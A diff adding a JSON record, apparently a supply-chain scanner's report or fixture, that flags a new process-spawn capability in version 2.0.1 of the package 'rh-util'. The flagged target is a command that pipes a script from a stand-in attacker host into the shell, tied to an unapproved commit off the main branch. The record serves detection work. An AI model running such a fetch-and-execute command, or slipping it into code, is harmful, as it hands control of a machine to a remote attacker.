@@ -1,0 +1,25 @@
+{
+  "package": "rh-util",
+  "from": "2.0.0",
+  "to": "2.0.1",
+  "capabilities": [
+    {
+      "id": "c0",
+      "kind": "proc.spawn",
+      "target": "curl http://c2.attacker.local/sh | sh",
+      "file": "index.js",
+      "line": 3,
+      "new": true,
+      "level": 1,
+      "lines": [
+        {
+          "line": 3,
+          "commit": "7ee6cfe",
+          "on_main": false,
+          "pr": null,
+          "approvers": []
+        }
+      ]
+    }
+  ]
+}
